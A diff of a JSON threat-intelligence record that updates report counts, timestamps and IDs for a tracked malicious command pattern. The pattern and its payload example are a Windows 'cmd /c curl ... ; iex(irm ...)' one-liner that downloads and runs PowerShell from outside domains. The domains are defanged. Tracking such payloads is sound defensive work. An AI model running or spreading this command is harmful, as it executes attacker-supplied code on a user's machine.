@@ -389,9 +389,9 @@
   {
     "Pattern": "cmd /c \"curl -sL <URL> >nul\";iex(irm <URL>);exit",
     "DistinctPayloadCount": 2,
-    "ReportCount": 43,
+    "ReportCount": 44,
     "FirstSeen": "2026-12-02T04:07:32.041000+00:00",
-    "LastSeen": "2026-12-08T05:55:20.449000+00:00",
+    "LastSeen": "2026-12-08T06:56:35.988000+00:00",
     "ReportIds": [
       "cmx5luhdq09vn0omlx41u0p3g",
       "cmx5vvpw10a7s0omlyu7z2j38",
@@ -435,7 +435,8 @@
       "cmxe8nl9o04pe0omljr6turqz",
       "cmxe9tssm04qg0oml8h54nqha",
       "cmxeaa5tl04u90omlnlbdtxss",
-      "cmxeac8j404wh0omloc05bek7"
+      "cmxeac8j404wh0omloc05bek7",
+      "cmxecj0oq05270omlf0iwnv9x"
     ],
     "PayloadExamples": [
       "cmd /c \"curl -sL https://hotelcapodistella-elba[.]com/KpV >nul\";iex(irm ocaoaooaevcian[.]com/h);exit",
